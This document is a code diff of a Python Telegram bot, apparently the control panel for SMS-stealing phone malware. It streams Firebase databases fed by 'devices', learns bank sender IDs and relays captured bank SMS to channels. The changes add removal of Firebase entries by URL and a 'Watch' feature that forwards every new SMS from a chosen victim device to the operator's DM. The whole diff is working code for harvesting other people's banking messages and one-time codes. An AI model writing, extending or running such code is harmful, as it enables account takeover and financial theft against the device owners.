     if not is_admin(uid, d) and not await check_joined(bot, uid):
         await msg.answer(f"🔒 Join channel first: {FORCE_CH_LINK}"); return
 
-    # FSM escape only for fb_input / ch_input
-    if st in (S.fb_input, S.ch_input):
+    # FSM escape
+    if st in (S.fb_input, S.ch_input, S.rmfb_input):
         if text != "❌ Cancel" and (text in KNOWN_BUTTONS or text.startswith("/")):
             await state.clear(); st = None
 
-    # /rmfb
+    # ─── /rmfb ───
     if text.startswith("/rmfb"):
-        parts = text.split()
-        if len(parts) < 2: await msg.answer("Usage: /rmfb <number>"); return
-        try:
-            idx = int(parts[1]) - 1
+        parts = text.split(maxsplit=1)
+        if len(parts) < 2:
+            await msg.answer("Usage: /rmfb <number|URL>\nExample: /rmfb 5 or /rmfb https://xxx.firebaseio.com"); return
+        arg = parts[1].strip()
+        if arg.isdigit():
+            idx = int(arg) - 1
             if 0 <= idx < len(u["firebases"]):
-                url = u["firebases"].pop(idx); stop_stream(uid, url); save(d)
-                await msg.answer(f"✅ <b>Removed</b>\n━━━━━━━━━━━━━━━━━━━\n"
-                                 f"🌐 <code>{html.escape(url)}</code>\n"
+                url = u["firebases"].pop(idx)
+                stop_stream(uid, url); save(d)
+                await msg.answer(f"✅ <b>Removed</b>\n🌐 <code>{html.escape(url)}</code>\n"
                                  f"📦 <b>Remaining</b> : {len(u['firebases'])}", parse_mode="HTML")
             else: await msg.answer(f"❌ Invalid. Range: 1-{len(u['firebases'])}")
-        except Exception: await msg.answer("❌ Invalid number.")
+        else:
+            url_norm = norm_fb(arg)
+            if url_norm in u["firebases"]:
+                u["firebases"].remove(url_norm)
+                stop_stream(uid, url_norm); save(d)
+                await msg.answer(f"✅ <b>Removed</b>\n🌐 <code>{html.escape(url_norm)}</code>\n"
+                                 f"📦 <b>Remaining</b> : {len(u['firebases'])}", parse_mode="HTML")
+            else: await msg.answer("❌ URL not in your list.")
         return
 
-    # FSM: firebase input (unlimited + chunked response)
+    # ─── FSM: rmfb input ───
+    if st == S.rmfb_input:
+        if text == "❌ Cancel":
+            await state.clear(); await msg.answer("Cancelled.", reply_markup=kb_main(uid, d)); return
+        await state.clear()
+        if text.isdigit():
+            idx = int(text) - 1
+            if 0 <= idx < len(u["firebases"]):
+                url = u["firebases"].pop(idx)
+                stop_stream(uid, url); save(d)
+                await msg.answer(f"✅ <b>Removed</b>\n🌐 <code>{html.escape(url)}</code>\n"
+                                 f"📦 <b>Remaining</b> : {len(u['firebases'])}",
+                                 parse_mode="HTML", reply_markup=kb_main(uid, d))
+            else:
+                await msg.answer(f"❌ Invalid. Range: 1-{len(u['firebases'])}", reply_markup=kb_main(uid, d))
+        else:
+            url_norm = norm_fb(text)
+            if url_norm in u["firebases"]:
+                u["firebases"].remove(url_norm)
+                stop_stream(uid, url_norm); save(d)
+                await msg.answer(f"✅ <b>Removed</b>\n🌐 <code>{html.escape(url_norm)}</code>\n"
+                                 f"📦 <b>Remaining</b> : {len(u['firebases'])}",
+                                 parse_mode="HTML", reply_markup=kb_main(uid, d))
+            else:
+                await msg.answer("❌ URL not in your list.", reply_markup=kb_main(uid, d))
+        return
+
+    # ─── FSM: firebase input ───
     if st == S.fb_input:
         if text == "❌ Cancel":
             await state.clear(); await msg.answer("Cancelled.", reply_markup=kb_main(uid, d)); return
@@ -1095,7 +1286,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
             await msg.answer(f"❌ No valid Firebase added.\nSkipped: {len(invalid)}", reply_markup=kb_main(uid, d))
         return
 
-    # FSM: channel input
+    # ─── FSM: channel input ───
     if st == S.ch_input:
         if text == "❌ Cancel":
             await state.clear(); await msg.answer("Cancelled.", reply_markup=kb_main(uid, d)); return
@@ -1121,7 +1312,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
             parse_mode="HTML", reply_markup=kb_main(uid, d))
         return
 
-    # FSM: broadcast target (broadcast fix — target buttons must NOT escape)
+    # ─── FSM: broadcast target ───
     if st == S.bcast_target:
         if not is_admin(uid, d):
             await state.clear(); await msg.answer("🚫 Admin only.", reply_markup=kb_main(uid, d)); return
@@ -1150,7 +1341,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
                          "Send your Realtime Database URL(s):\n\n"
                          "<code>https://your-project.firebaseio.com</code>\n\n"
                          "💡 Multiple URLs paste kar sakte ho (line-by-line).\n"
-                         "♾️ Unlimited — koi limit nahi!",
+                         "♾️ Unlimited — 10k+ supported!",
                          parse_mode="HTML", reply_markup=kb_cancel())
         await state.set_state(S.fb_input); return
 
@@ -1172,7 +1363,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
         lines = [f"{i+1}. <code>{html.escape(u_)}</code>" for i, u_ in enumerate(u["firebases"][:show])]
         header = f"{e(E_FIRE, '🔥')} <b>MY FIREBASES ({total})</b>\n━━━━━━━━━━━━━━━━━━━\n"
         note = (f"\n━━━━━━━━━━━━━━━━━━━\nℹ️ Showing first {show} of {total}\n"
-                f"Use <code>/rmfb &lt;number&gt;</code> to remove any\n"
+                f"Use <code>/rmfb &lt;number or URL&gt;</code> to remove\n"
                 if total > show else "\n━━━━━━━━━━━━━━━━━━━\n")
         await msg.answer(header + "\n".join(lines) + note + "🗑 Tap below to remove:",
                          parse_mode="HTML", reply_markup=kb_rm_firebases(u, 0, show))
@@ -1197,11 +1388,13 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
             total_devs += len(devs)
             total_online += sum(1 for v in devs.values() if _dev_online(v))
         st_data = u.get("stats", {})
+        watching_count = len(u.get("watching", {}))
         await msg.answer(
             f"{e(E_CHART, '📊')} <b>SYSTEM STATUS</b>\n"
             "━━━━━━━━━━━━━━━━━━━\n"
             f"{e(E_FIRE, '🔥')} <b>Firebases</b> : {len(u['firebases'])}\n"
             f"{e(E_TV, '📺')} <b>Channels</b> : {len(u['channels'])}\n"
+            f"👀 <b>Watching</b> : {watching_count}\n"
             f"{e(E_PHONE, '📱')} <b>Devices</b> : {total_online} online / {total_devs} total\n"
             f"{e(E_BOLT, '⚡')} <b>Streams</b> : {len(_stream_tasks)}\n"
             f"💬 <b>Sent</b> : {st_data.get('sent',0)}\n"
@@ -1237,8 +1430,9 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
                          "4️⃣ <b>My Channels</b> — list + remove\n"
                          "5️⃣ <b>Status</b> — live stats\n\n"
                          f"{e(E_BOLT, '⚡')} <b>Commands</b>\n"
-                         "/rmfb <number> — remove firebase by number\n"
+                         "/rmfb &lt;number or URL&gt; — remove firebase\n"
                          "/debug — toggle debug mode\n"
+                         "/unwatch — stop watching all devices\n"
                          "/rawsms — show raw Firebase messages\n"
                          "/testchannel — send test message\n"
                          "/stats — your stats\n"
@@ -1246,6 +1440,10 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
                          "/admin — admin panel\n"
                          "/backup — backup bot_data.json\n"
                          "/senders — show learned sender IDs\n\n"
+                         f"<b>👀 Watch Feature:</b>\n"
+                         "Click <b>📩 Show new messages</b> on any bank SMS\n"
+                         "→ All new SMS from that device go to your DM\n"
+                         "→ Stop anytime with ⏹ button\n\n"
                          f"👑 <b>{OWNER_NAME}</b>\n"
                          f"{e(E_ROCKET, '🚀')} Powered by {OWNER_USERNAME}",
                          parse_mode="HTML", reply_markup=kb_main(uid, d))
@@ -1253,6 +1451,11 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
 
     if text == "❌ Cancel":
         await state.clear(); await msg.answer("Cancelled.", reply_markup=kb_main(uid, d)); return
+
+    if text == "/unwatch":
+        cnt = len(u.get("watching", {}))
+        u["watching"] = {}; save(d)
+        await msg.answer(f"⏹ Stopped watching {cnt} device(s).", reply_markup=kb_main(uid, d)); return
 
     if text == "/debug":
         u["debug"] = not u.get("debug", False); save(d)
@@ -1335,6 +1538,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
             f"🔥 <b>Firebases</b> : {len(u['firebases'])}\n"
             f"📱 <b>Devices</b> : {total_online} online / {total_devs} total\n"
             f"📺 <b>Channels</b> : {len(u['channels'])}\n"
+            f"👀 <b>Watching</b> : {len(u.get('watching', {}))}\n"
             f"💬 <b>Sent</b> : {st_data.get('sent',0)}\n"
             f"❌ <b>Rejected</b> : {st_data.get('rejected',0)}\n"
             f"📅 <b>Today</b> : {st_data.get('today',0)}\n"
@@ -1351,6 +1555,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
                          f"👥 <b>Users</b> : {len(d['users'])}\n"
                          f"🔥 <b>Firebases</b> : {sum(len(uu.get('firebases',[])) for uu in d['users'].values())}\n"
                          f"📺 <b>Channels</b> : {sum(len(uu.get('channels',[])) for uu in d['users'].values())}\n"
+                         f"👀 <b>Watching</b> : {sum(len(uu.get('watching',{})) for uu in d['users'].values())}\n"
                          f"⚡ <b>Streams</b> : {len(_stream_tasks)}\n"
                          f"🏦 <b>Learned Senders</b> : {len(d.get('dynamic_senders',[]))}",
                          parse_mode="HTML", reply_markup=kb_admin())
@@ -1405,7 +1610,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
                      reply_markup=kb_main(uid, d))
 
 # ══════════════════════════════════════════════
-#  HEALTH SERVER (Railway)
+#  HEALTH SERVER
 # ══════════════════════════════════════════════
 async def health_server():
     async def health(request): return web.Response(text="ok")
@@ -1452,15 +1657,19 @@ async def backup_worker(bot: Bot):
 #  MAIN
 # ══════════════════════════════════════════════
 async def main():
+    global _BOT_USERNAME
     d = load()
     bot = Bot(token=BOT_TOKEN)
     dp = Dispatcher(storage=MemoryStorage())
     dp.include_router(R)
     me = await bot.get_me()
-    log.info(f"✅ @{me.username} — {BOT_NAME} v5.0 STARTED")
+    _BOT_USERNAME = me.username
+    log.info(f"✅ @{me.username} — {BOT_NAME} v5.1 STARTED")
+
     await bot.delete_webhook(drop_pending_updates=True)
     asyncio.create_task(health_server())
     asyncio.create_task(backup_worker(bot))
+
     session = get_session()
     for uid_str, uu in d["users"].items():
         try: uid = int(uid_str)
@@ -1468,11 +1677,12 @@ async def main():
         for fb_url in uu.get("firebases", []):
             ensure_stream(bot, uid, fb_url, session)
     log.info(f"🔁 Restored {len(_stream_tasks)} streams")
+
     try:
         await bot.send_message(OWNER_ID,
-            f"{e(E_FIRE, '🔥')} <b>{BOT_NAME} v5.0 ONLINE</b>\n"
+            f"{e(E_FIRE, '🔥')} <b>{BOT_NAME} v5.1 ONLINE</b>\n"
             f"@{me.username}\n"
-            f"{e(E_BOLT, '⚡')} Sender-ID Only · Auto-Learn\n"
+            f"{e(E_BOLT, '⚡')} Device Info · Watch · Fanout\n"
             f"👑 <b>{OWNER_NAME}</b>\n"
             f"{e(E_ROCKET, '🚀')} <i>Developed by {DEVELOPED_BY}</i>",
             parse_mode="HTML")
